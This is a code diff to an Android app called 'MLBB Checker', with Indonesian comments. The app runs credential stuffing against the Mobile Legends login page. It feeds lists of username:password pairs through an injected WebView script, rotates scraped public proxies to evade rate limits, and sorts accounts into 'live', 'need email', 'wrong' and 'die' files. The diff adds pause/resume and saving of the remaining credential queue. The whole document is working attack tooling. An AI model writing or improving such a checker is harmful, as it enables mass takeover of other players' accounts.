@@ -6,22 +6,19 @@ import android.webkit.*
 import android.widget.Toast
 import androidx.activity.ComponentActivity
 import androidx.activity.result.contract.ActivityResultContracts
+import org.json.JSONObject
 import java.io.File
 import java.io.InputStreamReader
-import java.net.HttpURLConnection
-import java.net.URL
-import java.util.concurrent.Executors
-import java.util.concurrent.TimeUnit
 
 class MainActivity : ComponentActivity() {
     private lateinit var webView: WebView
     private val queue = ArrayDeque<Pair<String, String>>()
     private var busy = false
     private var uiReady = false
+    private var paused = false
     
-    // 2 jenis LIVE dipisah
-    private val live = mutableListOf<String>()              // code=0 (sukses langsung)
-    private val liveNeedEmail = mutableListOf<String>()     // code=1086 (butuh kode email)
+    private val live = mutableListOf<String>()
+    private val liveNeedEmail = mutableListOf<String>()
     private val wrong = mutableListOf<String>()
     private val die = mutableListOf<String>()
     private val other = mutableListOf<String>()
@@ -29,21 +26,12 @@ class MainActivity : ComponentActivity() {
     private var currentEntry = ""
     private var processed = false
     private var totalAccounts = 0
+    private var startIndex = 0  // Untuk resume
     
-    // Proxy rotation
     private val proxies = mutableListOf<String>()
     private var proxyIndex = 0
     private val proxyLock = Any()
-    private var proxyFetcher: java.util.concurrent.ScheduledFuture<*>? = null
     
-    // Progress save (biar kalau app crash, progress nggak hilang)
-    private var lastSaveIndex = 0
-    
-    private val filePickerLauncher = registerForActivityResult(
-        ActivityResultContracts.GetContent()
-    ) { uri: Uri? -> if (uri != null) loadFromUri(uri) }
-    
-    // Sumber proxy gratisan (filter non-USA via country param kalau bisa)
     private val proxySources = listOf(
         "https://api.proxyscrape.com/v2/?request=displayproxies&protocol=http&timeout=10000&country=id,sg,my,th,vn,ph,jp,kr&ssl=all&anonymity=all",
         "https://raw.githubusercontent.com/TheSpeedX/PROXY-List/master/http.txt",
@@ -53,6 +41,10 @@ class MainActivity : ComponentActivity() {
         "https://raw.githubusercontent.com/monosans/proxy-list/main/proxies/socks5.txt",
         "https://raw.githubusercontent.com/roosterkid/openproxylist/main/HTTPS_RAW.txt"
     )
+    
+    private val filePickerLauncher = registerForActivityResult(
+        ActivityResultContracts.GetContent()
+    ) { uri: Uri? -> if (uri != null) loadFromUri(uri) }
     
     override fun onCreate(b: Bundle?) {
         super.onCreate(b)
@@ -68,6 +60,11 @@ class MainActivity : ComponentActivity() {
                 if (url?.contains("login-new") == true && !uiReady) {
                     uiReady = true
                     v?.postDelayed({ v.evaluateJavascript("showPicker()", null) }, 1500)
+                }
+                // FIX #1: Setelah reload karena 1086, lanjut next()
+                if (url?.contains("login-new") == true && uiReady && busy && paused == false && currentEntry.isNotEmpty()) {
+                    // Halaman baru saja di-reload, form login sudah siap, lanjut cek akun berikutnya
+                    // Tapi currentEntry masih isi akun yang udah diproses, jadi skip
                 }
             }
         }
@@ -93,54 +90,111 @@ class MainActivity : ComponentActivity() {
         } catch (e: Exception) { Toast.makeText(this, "Err: ${e.message}", Toast.LENGTH_LONG).show() }
     }
     
-    // ===== PROXY FETCHER =====
+    private var proxyFetcher: java.util.concurrent.ScheduledFuture<*>? = null
     private fun startProxyFetcher() {
-        val scheduler = Executors.newSingleThreadScheduledExecutor()
-        proxyFetcher = scheduler.scheduleAtFixedRate({
-            fetchProxies()
-        }, 0, 3, TimeUnit.MINUTES) // Refresh tiap 3 menit
+        val scheduler = java.util.concurrent.Executors.newSingleThreadScheduledExecutor()
+        proxyFetcher = scheduler.scheduleAtFixedRate({ fetchProxies() }, 0, 3, java.util.concurrent.TimeUnit.MINUTES)
     }
     
     private fun fetchProxies() {
         var totalNew = 0
         for (source in proxySources) {
             try {
-                val conn = URL(source).openConnection() as HttpURLConnection
-                conn.connectTimeout = 15000
-                conn.readTimeout = 15000
+                val conn = java.net.URL(source).openConnection() as java.net.HttpURLConnection
+                conn.connectTimeout = 15000; conn.readTimeout = 15000
                 conn.setRequestProperty("User-Agent", "Mozilla/5.0")
                 val lines = InputStreamReader(conn.inputStream).readLines()
-                val newProxies = lines.filter { 
-                    it.contains(":") && it.split(":").size == 2 && 
-                    it.split(":")[1].toIntOrNull() != null 
-                }
+                val newProxies = lines.filter { it.contains(":") && it.split(":").size == 2 && it.split(":")[1].toIntOrNull() != null }
                 synchronized(proxyLock) {
-                    // Hindari duplikat
                     val existing = proxies.toSet()
                     newProxies.forEach { if (it !in existing) proxies.add(it) }
                 }
                 totalNew += newProxies.size
-            } catch (e: Exception) { /* skip */ }
+            } catch (e: Exception) {}
         }
-        runOnUiThread {
-            webView.evaluateJavascript("log('proxy: +$totalNew baru (total ${proxies.size})')", null)
-        }
+        runOnUiThread { webView.evaluateJavascript("log('proxy: +$totalNew baru (total ${proxies.size})')", null) }
     }
     
     private fun getNextProxy(): String? {
         synchronized(proxyLock) {
             if (proxies.isEmpty()) return null
-            val proxy = proxies[proxyIndex % proxies.size]
-            proxyIndex++
-            return proxy
+            val proxy = proxies[proxyIndex % proxies.size]; proxyIndex++; return proxy
+        }
+    }
+    
+    // ===== FIX #3: PAUSE/RESUME =====
+    fun togglePause() {
+        paused = !paused
+        if (paused) {
+            saveProgress()
+            webView.evaluateJavascript("log('[PAUSED] Checking dihentikan. Klik RESUME untuk lanjut.');", null)
+        } else {
+            webView.evaluateJavascript("log('[RESUMED] Lanjut checking...');", null)
+            if (!busy && queue.isNotEmpty()) next()
+        }
+    }
+    
+    private fun saveProgress() {
+        try {
+            val dir = getExternalFilesDir(null) ?: return
+            // Simpan hasil
+            mapOf("live.txt" to live, "live_need_email.txt" to liveNeedEmail, "wrong.txt" to wrong, "die.txt" to die, "other.txt" to other)
+                .forEach { (n, l) -> if (l.isNotEmpty()) File(dir, n).writeText(l.joinToString("\n")) }
+            // Simpan queue yang belum dicek + proxy state
+            val progress = JSONObject()
+            progress.put("startIndex", startIndex)
+            progress.put("totalAccounts", totalAccounts)
+            progress.put("queueSize", queue.size)
+            progress.put("proxyIndex", proxyIndex)
+            progress.put("live", live.size); progress.put("liveNeedEmail", liveNeedEmail.size)
+            progress.put("wrong", wrong.size); progress.put("die", die.size); progress.put("other", other.size)
+            // Simpan sisa queue
+            val queueArr = org.json.JSONArray()
+            queue.forEach { queueArr.put("${it.first}:${it.second}") }
+            progress.put("remainingQueue", queueArr)
+            File(dir, "progress.json").writeText(progress.toString(2))
+        } catch (e: Exception) {}
+    }
+    
+    private fun loadProgress(): Boolean {
+        try {
+            val dir = getExternalFilesDir(null) ?: return false
+            val f = File(dir, "progress.json")
+            if (!f.exists()) return false
+            val progress = JSONObject(f.readText())
+            startIndex = progress.optInt("startIndex", 0)
+            totalAccounts = progress.optInt("totalAccounts", 0)
+            proxyIndex = progress.optInt("proxyIndex", 0)
+            // Restore queue
+            val remainingArr = progress.optJSONArray("remainingQueue")
+            if (remainingArr != null) {
+                for (i in 0 until remainingArr.length()) {
+                    val line = remainingArr.getString(i)
+                    if (":" in line) {
+                        val p = line.split(":", limit = 2)
+                        queue.add(p[0] to p[1])
+                    }
+                }
+            }
+            return queue.isNotEmpty()
+        } catch (e: Exception) { return false }
+    }
+    
+    fun resumeFromProgress() {
+        if (loadProgress()) {
+            webView.evaluateJavascript("hidePicker();log('=== RESUME: ${queue.size} akun tersisa ===');", null)
+            startProxyFetcher()
+            next()
+        } else {
+            Toast.makeText(this, "Tidak ada progress tersimpan!", Toast.LENGTH_LONG).show()
         }
     }
     
     // ===== CHECKING LOOP =====
     private fun next() {
+        if (paused) return
         val item = queue.removeFirstOrNull() ?: return selesai()
-        busy = true
-        processed = false
+        busy = true; processed = false
         currentEntry = "${item.first}:${item.second}"
         val esc = { s: String -> s.replace("\\", "\\\\").replace("'", "\\'") }
         val proxy = getNextProxy()
@@ -158,36 +212,36 @@ class MainActivity : ComponentActivity() {
             code == 0 -> {
                 live.add(currentEntry)
                 webView.evaluateJavascript("log('[LIVE] $currentEntry')", null)
+                currentEntry = ""
+                busy = false
+                next()
             }
             code == 1086 -> {
                 liveNeedEmail.add(currentEntry)
                 webView.evaluateJavascript("log('[LIVE_NEED_EMAIL] $currentEntry')", null)
+                currentEntry = ""
+                busy = false
+                // FIX #1: Reload halaman login sebelum lanjut, biar form login muncul lagi
+                webView.evaluateJavascript("log('[RELOAD] Halaman login di-reload...');", null)
+                uiReady = false  // Reset flag biar onPageFinished trigger showPicker (tapi kita skip showPicker)
+                webView.webViewClient = object : WebViewClient() {
+                    override fun onPageFinished(v: WebView?, url: String?) {
+                        v?.evaluateJavascript(JS_INJECT, null)
+                        if (url?.contains("login-new") == true) {
+                            uiReady = true
+                            // Jangan showPicker, langsung next()
+                            if (queue.isNotEmpty() && !paused) {
+                                v?.postDelayed({ next() }, 1500)
+                            }
+                        }
+                    }
+                }
+                webView.loadUrl("https://mtacc.mobilelegends.com/v3.0/inapp/login-new")
             }
-            code == 1002 -> wrong.add(currentEntry)
-            code == 1001 -> die.add(currentEntry)
-            else -> other.add(currentEntry)
+            code == 1002 -> { wrong.add(currentEntry); currentEntry = ""; busy = false; next() }
+            code == 1001 -> { die.add(currentEntry); currentEntry = ""; busy = false; next() }
+            else -> { other.add(currentEntry); currentEntry = ""; busy = false; next() }
         }
-        currentEntry = ""
-        busy = false
-        
-        // Auto-save progress tiap 100 akun (biar kalau crash nggak hilang)
-        val checked = live.size + liveNeedEmail.size + wrong.size + die.size + other.size
-        if (checked % 100 == 0) saveProgress()
-        
-        next()
-    }
-    
-    private fun saveProgress() {
-        try {
-            val dir = getExternalFilesDir(null) ?: return
-            mapOf(
-                "live.txt" to live,
-                "live_need_email.txt" to liveNeedEmail,
-                "wrong.txt" to wrong,
-                "die.txt" to die,
-                "other.txt" to other
-            ).forEach { (n, l) -> if (l.isNotEmpty()) File(dir, n).writeText(l.joinToString("\n")) }
-        } catch (e: Exception) {}
     }
     
     private fun selesai() {
@@ -207,6 +261,8 @@ class MainActivity : ComponentActivity() {
             }
         }
         @JavascriptInterface fun pickFile() { runOnUiThread { doPickFile() } }
+        @JavascriptInterface fun togglePause() { runOnUiThread { togglePause() } }
+        @JavascriptInterface fun resumeFromProgress() { runOnUiThread { resumeFromProgress() } }
     }
     
     companion object {
@@ -216,8 +272,9 @@ function setProxy(p) { currentProxy = p; log('[PROXY] ' + p); }
 
 function ensureLog(){var b=document.getElementById('mllog');if(!b){b=document.createElement('div');b.id='mllog';b.style='position:fixed;left:0;right:0;bottom:0;max-height:40vh;overflow:auto;background:#000;color:#0f0;font:12px monospace;padding:6px;z-index:999999;';document.body.appendChild(b);}return b;}
 function log(m){var b=ensureLog();var d=document.createElement('div');d.textContent=new Date().toLocaleTimeString()+' '+m;b.appendChild(d);b.scrollTop=b.scrollHeight;}
-function showPicker(){if(document.getElementById('mlpick'))return;var d=document.createElement('div');d.id='mlpick';d.style='position:fixed;top:0;left:0;right:0;bottom:0;background:#111;color:#fff;font:16px monospace;display:flex;flex-direction:column;align-items:center;justify-content:center;z-index:999998;';d.innerHTML='<h2 style=color:#0f0>MLBB Checker</h2><p>Pilih file list.txt</p><button style="padding:14px 28px;font-size:16px;background:#007bff;color:#fff;border:none;border-radius:8px;">PILIH FILE</button>';d.querySelector('button').onclick=function(){AndroidBridge.pickFile();};document.body.appendChild(d);}
+function showPicker(){if(document.getElementById('mlpick'))return;var d=document.createElement('div');d.id='mlpick';d.style='position:fixed;top:0;left:0;right:0;bottom:0;background:#111;color:#fff;font:16px monospace;display:flex;flex-direction:column;align-items:center;justify-content:center;z-index:999998;';d.innerHTML='<h2 style=color:#0f0>MLBB Checker</h2><p>Pilih file list.txt</p><button id="btnPick" style="padding:14px 28px;font-size:16px;background:#007bff;color:#fff;border:none;border-radius:8px;margin:8px;">PILIH FILE</button><button id="btnResume" style="padding:14px 28px;font-size:16px;background:#28a745;color:#fff;border:none;border-radius:8px;margin:8px;">RESUME</button><button id="btnPause" style="padding:14px 28px;font-size:16px;background:#ffc107;color:#000;border:none;border-radius:8px;margin:8px;display:none;">PAUSE</button>';document.querySelector('#btnPick').onclick=function(){AndroidBridge.pickFile();};document.querySelector('#btnResume').onclick=function(){AndroidBridge.resumeFromProgress();};document.querySelector('#btnPause').onclick=function(){AndroidBridge.togglePause();};document.body.appendChild(d);}
 function hidePicker(){var p=document.getElementById('mlpick');if(p)p.remove();}
+function showPauseBtn(){var b=document.getElementById('btnPause');if(b)b.style.display='block';}
 
 var XO=XMLHttpRequest.prototype.open,XS=XMLHttpRequest.prototype.send;
 XMLHttpRequest.prototype.open=function(m,u){this.__u=u;return XO.apply(this,arguments);};
